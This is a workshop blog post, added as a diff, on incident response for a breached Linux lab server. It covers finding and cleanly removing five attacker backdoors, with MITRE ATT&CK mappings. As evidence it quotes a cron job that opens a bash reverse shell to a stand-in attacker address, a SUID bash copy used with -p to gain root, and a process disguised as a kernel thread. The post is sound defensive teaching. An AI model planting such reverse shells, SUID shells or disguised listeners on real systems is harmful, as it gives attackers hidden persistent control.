@@ -1,0 +1,345 @@
+---
+title: "The Finale: Hunting Five Backdoors as Root"
+date: "2026-12-19T18:20:00.000Z"
+summary: "Getting in is one thing; staying in is what attackers really engineer. Five persistence tricks on a breached server, the one command that finds each, and how to clean them without breaking the machine."
+tags: ["linux", "incident-response", "persistence", "mitre-attack", "workshop"]
+series: "operation-lighthouse"
+seriesOrder: 8
+---
+
+<Objective>
+- Know the usual ways an attacker makes sure they can come back to a Linux server.
+- Run a basic incident response: enumerate, compare with what's normal, remove surgically, verify.
+- Find each of the five finale backdoors with one command, and remove it without breaking what the real admins need.
+- Map each one to its MITRE ATT&CK technique.
+- Understand why the scoreboard checked the server from the outside instead of trusting it.
+</Objective>
+
+Six rounds as `agent`, a user with almost no rights. For the finale, participants ran one more command:
+
+```bash
+ssh -t alice@lab.example.com -p 443 incident
+```
+
+and landed somewhere else: `root@lighthouse-prod`, a second container playing the production server the attacker had owned the night before. Root this time, with a note waiting in the home folder:
+
+```terminal title="/root/INCIDENT.txt"
+  ===================================================================
+   LIGHTHOUSE-PROD · INCIDENT RESPONSE
+  ===================================================================
+  You are root on the production server the attacker owned last night.
+  They left 5 ways to come back. Find them and remove them, surgically:
+  the server must keep working for the real admins.
+
+    1. a scheduled job that calls home
+    2. their SSH key next to the admin's
+    3. a second account with root powers
+    4. a SUID shell hidden somewhere
+    5. a process pretending to be a kernel thread, listening on a port
+
+  Then press "Scan" on the scoreboard. It tells you what is still there.
+  Broke everything? Ask an organizer to reset your server.
+```
+
+Every tool needed was already covered in parts 01 to 07. The finale is about using them under pressure, as the person who has to clean up.
+
+## How attackers come back
+
+Breaking into a server is expensive: a stolen password, a vulnerability, a phishing email. Once in, an attacker doesn't want to pay that price again, so the first thing they do is **persistence**: leaving one or more ways back that survive a password change, a reboot, or the admin killing their session. The classic Linux ones are exactly the five in the note:
+
+- something **scheduled** that calls them back (cron, systemd timers),
+- an **SSH key** added next to the legitimate ones,
+- an **extra account**, ideally with UID 0,
+- a **SUID binary** that turns any user into root,
+- a **listening process**, disguised so nobody looks at it twice.
+
+## The method
+
+Panicking and deleting things is how incident responders take production down. The routine is short:
+
+1. **Enumerate.** List everything in each place persistence can hide, not just what looks bad.
+2. **Compare with known-good.** A fresh install of the same system, a backup, the package database (`dpkg -S file` says which package owns a file; nothing owns the attacker's).
+3. **Remove surgically.** Only what the attacker added. The legitimate cron job, the admin's key, `root` itself and `/usr/bin/passwd`'s SUID bit all stay. The sixth challenge, *Surgeon*, only paid out if the server was still healthy.
+4. **Verify.** Check again, preferably from somewhere the attacker doesn't control.
+
+On a real incident there's a step zero: **preserve evidence** (copies of logs, a disk image, memory) before changing anything, and often the right answer is to rebuild the server from scratch rather than clean it. The finale skips that and practises the cleaning.
+
+The log already tells most of the story. Four lines in `/var/log/auth.log`:
+
+```terminal title="/var/log/auth.log on lighthouse-prod"
+$ cat /var/log/auth.log
+Nov 25 02:14:07 lighthouse-prod sshd[811]: Accepted password for admin from 203.0.113.9 port 50122 ssh2
+Nov 25 02:16:41 lighthouse-prod sudo:    admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/bash
+Nov 25 02:19:03 lighthouse-prod useradd[902]: new user: name=sysbackup, UID=0, GID=0, home=/root, shell=/bin/bash
+Nov 25 02:21:55 lighthouse-prod CRON[915]: (root) RELOAD (/etc/cron.d/sys-maintenance)
+```
+
+A password login for `admin` from an outside address at 2 a.m. Two minutes later, a root shell through `sudo`. Then a new account with UID 0, and a cron file appearing. (The address is a documentation one here.)
+
+## Try it
+
+Look first: the removal commands appear as you discover things. Then press *Scan* to see what the real scoreboard would have said. Breaking the server is allowed; it's a simulation.
+
+<IncidentHunt fig="01" />
+
+## The five, one by one
+
+### 1. A job that calls home
+
+```terminal title="cron"
+$ crontab -l
+no crontab for root
+$ ls /etc/cron.d
+e2scrub_all
+sys-maintenance
+tmp-cleanup
+$ cat /etc/cron.d/sys-maintenance
+SHELL=/bin/bash
+*/5 * * * * root /bin/bash -c 'bash -i >& /dev/tcp/203.0.113.9/4444 0>&1'
+```
+
+`crontab -l` only shows root's personal crontab, which is empty; the job lives in `/etc/cron.d`, the system folder (part 06). Every 5 minutes, as root, it opens a TCP connection to the attacker (bash's special `/dev/tcp/host/port` path) and plugs an interactive shell into it: a **reverse shell**. The attacker only has to listen on port 4444 and wait at most five minutes.
+
+**Fix:** `rm /etc/cron.d/sys-maintenance`. Not `rm /etc/cron.d/*`: `tmp-cleanup` is the admins' job and `e2scrub_all` comes with Ubuntu. (One honest detail: the finale box didn't run a cron daemon, so this job never actually fired during the workshop. The file is what matters, and what the scanner checked.)
+
+### 2. A spare key
+
+```terminal title="root's authorized keys (shortened)"
+$ cat /root/.ssh/authorized_keys
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI… admin@lighthouse
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI… x@kali
+```
+
+Each line is a public key allowed to log in as root without a password (part 05). The comment at the end is free text, so it proves nothing, but here it's not subtle: `kali` is the usual attack distribution. On a real server, compare the keys themselves against the ones your team actually uses.
+
+**Fix:** delete that one line, with an editor or `sed -i '/x@kali$/d' /root/.ssh/authorized_keys`. Deleting the whole file also removes the attacker, and locks the real admin out.
+
+### 3. A second root
+
+```terminal title="who is UID 0?"
+$ awk -F: '$3 == 0' /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+sysbackup:x:0:0:System Backup:/root:/bin/bash
+```
+
+The kernel only knows numbers (part 05). Any account whose third field is `0` *is* root, whatever its name. `sysbackup` sounds like something an admin would create, which is the point; it also has its own password in `/etc/shadow`, so it survives a change of root's password.
+
+**Fix:** `userdel -f sysbackup`. It prints a scary line, and works:
+
+```terminal title="deleting the second root"
+$ userdel -f sysbackup
+userdel: user sysbackup is currently used by process 1
+$ awk -F: '$3 == 0' /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+```
+
+"Used by process 1" because to the kernel, `sysbackup`'s processes and root's are the same thing. The same warning appears for `userdel -f root`, which goes ahead and deletes `root` itself, leaving `sysbackup` as the only UID-0 account. I checked: it's the fastest way to fail *Surgeon*.
+
+### 4. A magic shell
+
+```terminal title="every SUID file on the box"
+$ find / -perm -4000 -type f 2>/dev/null
+/var/tmp/.X11-cache/dbus-launch
+/usr/lib/openssh/ssh-keysign
+/usr/bin/umount
+/usr/bin/gpasswd
+/usr/bin/passwd
+/usr/bin/chfn
+/usr/bin/su
+/usr/bin/chsh
+/usr/bin/newgrp
+/usr/bin/mount
+/usr/bin/sudo
+$ ls -la /var/tmp/.X11-cache/
+total 1424
+drwxr-xr-x 2 root root    4096 Dec 19 14:47 .
+drwxrwxrwt 1 root root    4096 Dec 19 14:47 ..
+-rwsr-xr-x 1 root root 1446024 Dec 19 14:47 dbus-launch
+```
+
+Ten of those are normal on Ubuntu and belong to packages. One is a 1.4 MB "dbus-launch" in a hidden folder under `/var/tmp`: a byte-for-byte copy of bash with the SUID bit set. Any user who runs it gets root:
+
+```terminal title="what the magic shell does for a normal user"
+$ id
+uid=1000(admin) gid=1000(admin) groups=1000(admin)
+$ /var/tmp/.X11-cache/dbus-launch -p -c id
+uid=1000(admin) gid=1000(admin) euid=0(root) groups=1000(admin)
+$ cmp /var/tmp/.X11-cache/dbus-launch /usr/bin/bash && echo identical
+identical
+$ dpkg -S /var/tmp/.X11-cache/dbus-launch
+dpkg-query: no path found matching pattern /var/tmp/.X11-cache/dbus-launch
+```
+
+`euid=0`: the effective user is root (part 05). Bash drops that privilege by itself unless started with `-p`, which is exactly why attackers use `-p`. That's what makes it an emergency: whoever gets *any* account on this machine, even a web server's, is root a second later. `dpkg -S` confirms no package owns it.
+
+**Fix:** `rm -r /var/tmp/.X11-cache`, or at least `chmod u-s` the copy. Never `chmod u-s /usr/bin/passwd`: then nobody but root can change their password.
+
+### 5. A kernel thread that isn't
+
+```terminal title="who listens, and who is it really?"
+$ ss -tlnp
+State  Recv-Q Send-Q Local Address:Port Peer Address:Port Process
+LISTEN 0      5            0.0.0.0:4444      0.0.0.0:*    users:(("python3",pid=10,fd=3))
+$ ps aux
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root           1  0.2  0.0   1064   728 ?        Ss   14:47   0:00 /sbin/docker-init -- /usr/local/sbin/lighthouse-prod-init
+root           7  0.0  0.0   2704  1504 ?        S    14:47   0:00 sleep infinity
+root          10  0.1  0.0  15488 10936 ?        S    14:47   0:00 [kworker/0:2] -
+$ ps -o pid,ppid,comm,args -p 10
+    PID    PPID COMMAND         COMMAND
+     10       7 python3         [kworker/0:2] -
+$ ls -l /proc/10/exe
+lrwxrwxrwx 1 root root 0 Dec 19 14:47 /proc/10/exe -> /usr/bin/python3.12
+```
+
+In `ps aux`, PID 10 looks like the kernel's worker threads, which always appear in square brackets. But a program can set its own name (`exec -a "[kworker/0:2]" python3`), and the disguise has holes everywhere:
+
+- `ss -tlnp` names the real program: `python3`.
+- Real kernel threads have no memory of their own: `VSZ` and `RSS` are 0. This one has 15 MB of virtual memory, 11 MB of it resident.
+- On a normal host, kernel threads are children of `kthreadd`, PID 2. This one's parent is PID 7.
+- `/proc/<pid>/exe` points to the real binary. For a kernel thread it points nowhere.
+
+**Fix:** `kill 10`. The port closes. PID 10 then shows up as `[python3] <defunct>`, a zombie, because its parent (`sleep`) never collects dead children. A zombie holds no port and runs no code: harmless.
+
+## The ATT&CK names
+
+MITRE ATT&CK is the shared vocabulary for attacker behaviour; detection rules, threat reports and incident write-ups all reference its IDs. The finale's five tricks, checked on [attack.mitre.org](https://attack.mitre.org/) (v20.1):
+
+- **Cron job** → [T1053.003 Scheduled Task/Job: Cron](https://attack.mitre.org/techniques/T1053/003/). The reverse shell it runs is [T1059.004 Command and Scripting Interpreter: Unix Shell](https://attack.mitre.org/techniques/T1059/004/).
+- **Attacker key** → [T1098.004 Account Manipulation: SSH Authorized Keys](https://attack.mitre.org/techniques/T1098/004/).
+- **`sysbackup`** → [T1136.001 Create Account: Local Account](https://attack.mitre.org/techniques/T1136/001/).
+- **SUID bash** → [T1548.001 Abuse Elevation Control Mechanism: Setuid and Setgid](https://attack.mitre.org/techniques/T1548/001/); hiding it in a dot-folder under a plausible name adds [T1564.001 Hidden Files and Directories](https://attack.mitre.org/techniques/T1564/001/) and [T1036.005 Match Legitimate Resource Name or Location](https://attack.mitre.org/techniques/T1036/005/).
+- **Fake kworker** → [T1036 Masquerading](https://attack.mitre.org/techniques/T1036/).
+
+## Who checks the checker
+
+The *Scan* button on the scoreboard never asked the box anything. A compromised machine can lie: the attacker can replace `ps`, `ls` or `ss` with versions that hide their files and processes (that's what a rootkit does). So the scanner looked from the host, outside the container: it copied files out with `docker cp` (the cron folder, `authorized_keys`, `/etc/passwd`, the SUID shell, `/usr/bin/passwd`) and read the box's listening sockets from `/proc/<pid>/net/tcp` on the host. Nothing it relied on ran inside the box.
+
+That's the general lesson: **don't trust the tools of the machine you're investigating**. Real responders boot from clean media, read the disk from another machine, or use tools they brought with them.
+
+The checker had one blind spot, which only showed up when replaying it for this post. Killing the box's main process (`kill 7`, or `kill 1`) restarts the container, and the fake kworker only starts on first boot. So the listener disappears and the *Listener* check passes without anyone finding it. You can try it in the simulation above. On a real server the attacker would have made the listener restart with the machine, and that "fix" would have lasted until the next reboot. TODO(taha): say whether anyone passed the finale this way, if the scoreboard data shows it.
+
+## In the lab: the finale
+
+The six challenges were checked by the scanner (*scan* type): 150 points for each backdoor, 250 for *Surgeon*, 1,000 in all.
+
+<Lab title="fx-cron · Scheduled return (150 pts)" quest="Operation Lighthouse, finale">
+
+**The problem.** A scheduled job reopens a connection to the attacker every 5 minutes. Remove it, keep the legitimate jobs.
+
+<Solution>
+
+```bash
+ls /etc/cron.d; cat /etc/crontab; crontab -l
+rm /etc/cron.d/sys-maintenance
+```
+
+The scanner looked for any non-commented line containing `/dev/tcp/` in `/etc/cron.d`, `/etc/crontab` and `/var/spool/cron`. Commenting the line out would also have passed; deleting the file is cleaner.
+
+</Solution>
+</Lab>
+
+<Lab title="fx-key · Spare key (150 pts)" quest="Operation Lighthouse, finale">
+
+**The problem.** The attacker added their SSH key to root's authorized keys. Remove theirs, keep the admin's.
+
+<Solution>
+
+```bash
+sed -i '/x@kali$/d' /root/.ssh/authorized_keys     # or nano, and delete the line
+```
+
+The scanner compared the file against both keys of the original image: the attacker's must be gone, the admin's must still be there (for *Surgeon*).
+
+</Solution>
+</Lab>
+
+<Lab title="fx-user · Second root (150 pts)" quest="Operation Lighthouse, finale">
+
+**The problem.** There is a second account with root powers (UID 0). Delete it.
+
+<Solution>
+
+```bash
+awk -F: '$3 == 0' /etc/passwd
+userdel -f sysbackup
+```
+
+Ignore the "currently used by process 1" warning. Changing the UID in `/etc/passwd` by hand also passes the check, but leaves an account nobody asked for.
+
+</Solution>
+</Lab>
+
+<Lab title="fx-suid · Magic shell (150 pts)" quest="Operation Lighthouse, finale">
+
+**The problem.** A SUID copy of a shell is hidden somewhere: anyone who runs it becomes root. Find it and neutralize it.
+
+<Solution>
+
+```bash
+find / -perm -4000 -type f 2>/dev/null
+rm -r /var/tmp/.X11-cache          # or: chmod u-s /var/tmp/.X11-cache/dbus-launch
+```
+
+The one SUID file that isn't in `/usr/bin` or `/usr/lib`, in a hidden folder under a world-writable directory, with the size of bash.
+
+</Solution>
+</Lab>
+
+<Lab title="fx-proc · Listener (150 pts)" quest="Operation Lighthouse, finale">
+
+**The problem.** A process pretending to be a kernel thread is listening for the attacker on a port. Kill it.
+
+<Solution>
+
+```bash
+ss -tlnp                 # port 4444, users:(("python3",pid=10,...))
+kill 10
+```
+
+`ss -tlnp` gives the PID directly, without even looking at the disguise.
+
+</Solution>
+</Lab>
+
+<Lab title="fx-clean · Surgeon (250 pts)" quest="Operation Lighthouse, finale">
+
+**The problem.** All five backdoors gone AND the server still healthy: root intact, the admin's key kept, the legit cron job kept, passwd still SUID.
+
+<Solution>
+
+The five fixes above, and nothing more. The scanner's checks for "healthy": `root:x:0:0:…:/bin/bash` still in `/etc/passwd`, the admin's key still in `authorized_keys`, `/etc/cron.d/tmp-cleanup` still there, `/usr/bin/passwd` still SUID. Each mistake is named in the result (`you broke: admin's key, passwd still SUID`), which is kinder than production.
+
+</Solution>
+</Lab>
+
+<Mistake>
+
+Cleaning with a flamethrower. `rm /etc/cron.d/*`, `rm /root/.ssh/authorized_keys`, `chmod u-s` on everything `find` lists, `userdel` on every UID-0 account: each one removes the backdoor *and* something the real admins need. Replayed against the real scanner, wiping the cron folder failed *Surgeon* with `you broke: legit cron job`, deleting the keys file and un-SUIDing `passwd` with `you broke: admin's key, passwd still SUID`, and `userdel -f root` deleted root itself.
+
+</Mistake>
+
+<Quiz>
+  <Q q="Why not just delete every cron job?" a="Because some of them are legitimate.">Here, the admins' `tmp-cleanup` and Ubuntu's `e2scrub_all`. On a real server, backups, certificate renewals and log rotation live there too. Remove only what the attacker added.</Q>
+  <Q q="How do you spot a fake kernel thread?" a="Look past the name.">`ss -tlnp` or `/proc/<pid>/exe` shows the real program; real kernel threads use no memory (VSZ 0), have `kthreadd` (PID 2) as their parent, and never listen on a port.</Q>
+  <Q q="Why is a SUID copy of bash in /var/tmp an emergency?" a="Anyone with any account becomes root with one command.">`bash -p` keeps the root effective UID. It turns every small compromise (a web app, a weak password) into full control of the machine.</Q>
+  <Q q="Why did the scoreboard check the box from outside?" a="Because a compromised machine can lie.">Replaced `ps`, `ls` or `ss` can hide the attacker. The scanner read the files and sockets from the host instead.</Q>
+</Quiz>
+
+<CheatSheet title="cheat sheet · part 08">
+
+```bash
+last -a | head; grep -E 'Accepted|sudo|useradd' /var/log/auth.log    # who came in, what they did
+ls /etc/cron.d; cat /etc/crontab; crontab -l; ls /var/spool/cron/crontabs; systemctl list-timers
+cat /root/.ssh/authorized_keys /home/*/.ssh/authorized_keys
+awk -F: '$3 == 0' /etc/passwd
+find / -perm -4000 -type f 2>/dev/null; dpkg -S FILE
+ss -tlnp; ps -o pid,ppid,comm,args -p PID; ls -l /proc/PID/exe
+userdel -f NAME; chmod u-s FILE; kill PID
+```
+
+</CheatSheet>
+
+Sources: MITRE ATT&CK technique pages linked above, [`crontab(5)`](https://man7.org/linux/man-pages/man5/crontab.5.html), [`sshd(8)` AUTHORIZED_KEYS FILE FORMAT](https://man.openbsd.org/sshd.8#AUTHORIZED_KEYS_FILE_FORMAT), [`find(1)`](https://man7.org/linux/man-pages/man1/find.1.html), [`proc(5)`](https://man7.org/linux/man-pages/man5/proc.5.html). Every output in this post comes from the workshop's own finale image, rebuilt and run with the platform's settings; the scanner verdicts from its real scanner code. The attacker's address is replaced with a documentation one.
+
+Next: how all of this ran. One hacked server per participant (two containers each: the lab and this box), on AWS, for about $0.24 an hour.
